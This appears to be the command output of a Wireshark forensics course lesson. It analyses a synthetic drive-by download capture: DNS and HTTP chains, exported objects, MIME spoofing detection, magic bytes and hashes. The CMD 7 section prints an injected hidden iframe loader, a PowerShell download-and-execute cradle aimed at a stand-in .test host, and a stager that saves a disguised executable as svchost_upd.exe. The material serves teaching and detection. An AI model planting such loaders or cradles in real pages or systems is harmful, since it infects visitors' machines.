@@ -1,0 +1,102 @@
+=== CMD 1: capinfos -c -s -u -a -e ===
+File name:           /workspace/wireshark-course/lesson-18/lesson18_driveby_payloads.pcap
+Number of packets:   70
+File size:           10 kB
+Capture duration:    4.820000 seconds
+Earliest packet time: 2025-12-20 11:00:00.040000
+Latest packet time:   2025-12-20 11:00:04.860000
+
+=== CMD 2: DNS Resolution Timeline ===
+frame.number|ip.dst|dns.qry.name|dns.a
+2|192.168.80.112|intranet-portal.test|203.0.113.20
+14|192.168.80.104|daily-tech-brief.test|203.0.113.40
+36|192.168.80.104|cdn-assets-sync.test|203.0.113.55
+58|192.168.80.104|media-cache-node.test|203.0.113.88
+
+=== CMD 3: HTTP Request Chain (Host, URI, Referer, User-Agent) ===
+frame.number|ip.src|ip.dst|http.host|http.request.uri|http.referer|http.user_agent
+6|192.168.80.112|203.0.113.20|intranet-portal.test|/dashboard.html||Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+18|192.168.80.104|203.0.113.40|daily-tech-brief.test|/articles/cloud-trends.html||Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+28|192.168.80.104|203.0.113.40|daily-tech-brief.test|/static/site_icon.png|http://daily-tech-brief.test/articles/cloud-trends.html|Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+40|192.168.80.104|203.0.113.55|cdn-assets-sync.test|/js/loader.js|http://daily-tech-brief.test/articles/cloud-trends.html|Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+50|192.168.80.104|203.0.113.55|cdn-assets-sync.test|/updates/stage2_dropper.ps1||Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.19041.4046
+62|192.168.80.104|203.0.113.88|media-cache-node.test|/img/banner_logo.png||Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.19041.4046
+
+=== CMD 4: Victim-Only HTTP Requests (192.168.80.104) ===
+frame.number|frame.time_relative|http.host|http.request.uri|http.referer|http.user_agent
+18|0.903000000|daily-tech-brief.test|/articles/cloud-trends.html||Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+28|1.177000000|daily-tech-brief.test|/static/site_icon.png|http://daily-tech-brief.test/articles/cloud-trends.html|Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+40|1.549000000|cdn-assets-sync.test|/js/loader.js|http://daily-tech-brief.test/articles/cloud-trends.html|Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+50|3.443000000|cdn-assets-sync.test|/updates/stage2_dropper.ps1||Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.19041.4046
+62|4.745000000|media-cache-node.test|/img/banner_logo.png||Mozilla/5.0 (Windows NT; Windows NT 10.0; en-US) WindowsPowerShell/5.1.19041.4046
+
+=== CMD 5: HTTP Responses (Status, Content-Type, Content-Length) ===
+frame.number|ip.src|ip.dst|http.response.code|http.content_type|http.content_length
+8|203.0.113.20|192.168.80.112|200|text/html; charset=utf-8|157
+20|203.0.113.40|192.168.80.104|200|text/html; charset=utf-8|498
+30|203.0.113.40|192.168.80.104|200|image/png|76
+42|203.0.113.55|192.168.80.104|200|application/javascript|320
+52|203.0.113.55|192.168.80.104|200|text/plain; charset=utf-8|298
+66|203.0.113.88|192.168.80.104|200|image/png|2048
+
+=== CMD 6: Export HTTP Objects ===
+total 64
+drwxr-xr-x    2 box  box   4096 Dec 20 12:57 .
+drwxrwxrwt. 163 root root 32768 Dec 20 12:57 ..
+-rw-r--r--    1 box  box   2048 Dec 20 12:57 banner_logo.png
+-rw-r--r--    1 box  box    498 Dec 20 12:57 cloud-trends.html
+-rw-r--r--    1 box  box    157 Dec 20 12:57 dashboard.html
+-rw-r--r--    1 box  box    320 Dec 20 12:57 loader.js
+-rw-r--r--    1 box  box     76 Dec 20 12:57 site_icon.png
+-rw-r--r--    1 box  box    298 Dec 20 12:57 stage2_dropper.ps1
+
+=== CMD 7: Inspect Compromised HTML & Stagers ===
+--- cloud-trends.html ---
+<!DOCTYPE html><html><head><title>Enterprise Cloud Trends 2026</title></head><body><h1>Enterprise Cloud Adoption Trends 2026</h1><p>Organizations continue migrating hybrid workloads into automated telemetry pipelines.</p><img src="/static/site_icon.png" alt="Daily Tech Brief"><!-- Injected drive-by loader tag --><iframe src="http://cdn-assets-sync.test/js/loader.js" width="0" height="0" style="display:none"></iframe><script src="http://cdn-assets-sync.test/js/loader.js"></script></body></html>
+--- loader.js ---
+// ECACADEMY-SYNTHETIC-LAB-LOADER (100% benign simulation)
+const stage2Url = 'http://cdn-assets-sync.test/updates/stage2_dropper.ps1';
+const cmd = 'powershell.exe -NoP -W Hidden -Exec Bypass -Command IEX (New-Object Net.WebClient).DownloadString("' + stage2Url + '")';
+console.log('Simulated drive-by trigger ->', cmd);
+
+--- stage2_dropper.ps1 ---
+# ECACADEMY-SYNTHETIC-LAB-STAGER (100% benign simulation)
+$PayloadUrl = 'http://media-cache-node.test/img/banner_logo.png'
+$OutFile    = Join-Path $env:TEMP 'svchost_upd.exe'
+Invoke-WebRequest -Uri $PayloadUrl -OutFile $OutFile
+Write-Output '[LAB] Downloaded disguised stage-3 payload to' $OutFile
+
+=== CMD 8: file Classification (MIME-Type Spoofing Detection) ===
+/tmp/l18_carved/banner_logo.png:    PE32 executable for MS Windows 0.00 (GUI), Intel i386
+/tmp/l18_carved/cloud-trends.html:  HTML document, ASCII text, with very long lines (498), with no line terminators
+/tmp/l18_carved/dashboard.html:     HTML document, ASCII text, with no line terminators
+/tmp/l18_carved/loader.js:          ASCII text
+/tmp/l18_carved/site_icon.png:      PNG image data, 8 x 8, 8-bit/color RGBA, non-interlaced
+/tmp/l18_carved/stage2_dropper.ps1: ASCII text
+
+=== CMD 9: Magic Bytes Comparison (od -tx1z) ===
+--- site_icon.png (Genuine PNG) ---
+000000 89 50 4e 47 0d 0a 1a 0a 00 00 00 0d 49 48 44 52  >.PNG........IHDR<
+000010 00 00 00 08 00 00 00 08 08 06 00 00 00 c4 0f be  >................<
+000020 8b 00 00 00 13 49 44 41 54 78 9c 63 50 ba fc ee  >.....IDATx.cP...<
+000030
+--- banner_logo.png (Disguised PE Executable) ---
+000000 4d 5a 90 00 03 00 00 00 00 00 00 00 00 00 00 00  >MZ..............<
+000010 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00  >................<
+*
+000030 00 00 00 00 00 00 00 00 00 00 00 00 80 00 00 00  >................<
+000040 00 00 00 00 00 00 00 00 00 00 00 00 00 00 54 68  >..............Th<
+000050 69 73 20 70 72 6f 67 72 61 6d 20 63 61 6e 6e 6f  >is program canno<
+000060 74 20 62 65 20 72 75 6e 20 69 6e 20 44 4f 53 20  >t be run in DOS <
+000070 6d 6f 64 65 2e 0d 0a 24 00 00 00 00 00 00 00 00  >mode...$........<
+000080 50 45 00 00 4c 01 01 00 00 00 00 00 00 00 00 00  >PE..L...........<
+000090 00 00 00 00 e0 00 02 01 0b 01 00 00 00 00 00 00  >................<
+0000a0
+
+=== CMD 10: SHA-256 Forensic Hashes ===
+250c2650743141b99e863eced2ab24ea8d3bbc8c5ee29227949d784784ba70f5  /tmp/l18_carved/banner_logo.png
+5a8305629e28c19f1fb9735f9a205008b28474e803ae5cb47030452a18ec1db4  /tmp/l18_carved/cloud-trends.html
+9fa86aa200032858b4e7e3d38861b1ec4756ca77aa0d86a7b695e1e6a52119cb  /tmp/l18_carved/dashboard.html
+da583064de4fe644f950be4c772d3821e3d036cc7ce58096e8a0cb1ef58e5d9a  /tmp/l18_carved/loader.js
+f959304232c1eb85531ab53a26d81b6682abb905992f930aaa56c1a6fe026b0d  /tmp/l18_carved/site_icon.png
+822584ffafe8c6aac60b6c0d2c2a7dd14704f3616a4b33813cc691ad4d3ca530  /tmp/l18_carved/stage2_dropper.ps1
